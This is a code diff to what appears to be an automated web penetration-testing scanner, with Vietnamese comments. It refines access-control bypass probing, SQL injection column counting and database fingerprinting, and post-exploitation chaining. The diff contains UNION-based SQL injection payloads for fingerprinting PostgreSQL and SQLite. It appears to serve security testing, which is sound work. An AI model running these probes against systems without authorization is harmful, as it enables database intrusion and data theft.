@@ -56,6 +56,27 @@ def _dispatch(dispatcher: Any, method: str, path: str, **kwargs: Any) -> Any:
     return dispatcher.dispatch(method=method, path=path, **kwargs)
 
 
+def _anonymous_dispatcher(dispatcher: Any) -> tuple[Any, bool]:
+    """Dispatcher riêng cho request anon: KHÔNG gắn auth token/cookie phiên.
+
+    Gửi request "anon" qua dispatcher chính (đang gắn AuthSession + cookie
+    jar) thì anon thực chất vẫn là authed, access_gained luôn False.
+    Trả (dispatcher_anon, cần_đóng). Dispatcher giả trong test không có
+    base_url thì dùng lại chính nó.
+    """
+    base_url = getattr(dispatcher, "base_url", None)
+    if not base_url:
+        return dispatcher, False
+    from .tools import HttpDispatcher
+
+    anon = HttpDispatcher(
+        base_url=base_url,
+        proxy_prefix=getattr(dispatcher, "proxy_prefix", "") or "",
+        timeout=getattr(dispatcher, "timeout", 5.0),
+    )
+    return anon, True
+
+
 def probe_token_chain(
     dispatcher: Any,
     token: str,
@@ -92,12 +113,21 @@ def probe_token_chain(
 
     ordered.sort(key=_rank)
     budget = max_requests
+    anon_dispatcher, _close_anon = _anonymous_dispatcher(dispatcher)
+    try:
+        return _probe_token_chain_inner(dispatcher, anon_dispatcher, token, ordered, budget, steps, _rank)
+    finally:
+        if _close_anon:
+            anon_dispatcher.close()
+
+
+def _probe_token_chain_inner(dispatcher, anon_dispatcher, token, ordered, budget, steps, _rank):
     for path in ordered:
         if budget < 2:
             break
         budget -= 2
         try:
-            anon = _dispatch(dispatcher, "GET", path)
+            anon = _dispatch(anon_dispatcher, "GET", path)
             authed = _dispatch(
                 dispatcher, "GET", path,
                 headers={"Authorization": f"Bearer {token}"},
@@ -193,7 +223,16 @@ def probe_sqli_context(
             columns = n - 1 if n > 1 else None
             break
     else:
-        columns = max_columns
+        # ORDER BY tới max vẫn không lỗi: endpoint an toàn (ORM/parameterized),
+        # payload không tới được SQL, hoặc số cột > max — cả ba đều KHÔNG
+        # kết luận được column_count. Báo indeterminate thay vì bịa = max
+        # rồi bắn UNION vô ích.
+        result["column_count"] = None
+        result["indeterminate"] = (
+            f"ORDER BY 1..{max_columns} không gây lỗi: không xác định được số cột "
+            "(endpoint có thể đã parameterized/an toàn)"
+        )
+        return result
     result["column_count"] = columns
 
     if columns:
@@ -214,7 +253,7 @@ def probe_sqli_context(
             ("postgresql", f"{base_value}' UNION SELECT {','.join(['version()'] + ['NULL'] * (columns - 1))}-- -",
              re.compile(r"PostgreSQL \d+", re.IGNORECASE)),
             ("sqlite", f"{base_value}' UNION SELECT {','.join(['sqlite_version()'] + ['NULL'] * (columns - 1))}-- -",
-             re.compile(r"^\d+\.\d+\.\d+$")),
+             re.compile(r"(?<![\d.])\d+\.\d+\.\d+(?![\d.])")),
         )
         for db_name, payload, sign in fingerprints:
             try:
@@ -225,6 +264,10 @@ def probe_sqli_context(
             if res.is_blocked:
                 continue
             match = sign.search(res.response_body or "")
+            # Version-like string có sẵn trong baseline (vd số phiên bản
+            # app) không phải fingerprint DB.
+            if match and match.group(0) in (baseline.response_body or ""):
+                match = None
             if match:
                 result["db_fingerprint"] = {"db": db_name, "evidence": _evidence(match.group(0), 120)}
                 break
@@ -286,6 +329,12 @@ def run_post_exploitation(
         case = case_by_key.get(
             (res.get("endpoint"), res.get("method"), res.get("family"), res.get("target_param"))
         )
+        if case is not None and res.get("final_extra_fields") is not None:
+            # Case gốc chưa có field đã vá 400/422 + CSRF token thu được
+            # trong vòng chính; probe nối chuỗi dùng bản đã vá nếu không
+            # sẽ ăn lại 400/403.
+            case = dict(case)
+            case["extra_fields"] = dict(res["final_extra_fields"])
         family = str(res.get("family") or "").upper()
         steps_before = len(report["steps"])
         token = secrets.get("token")
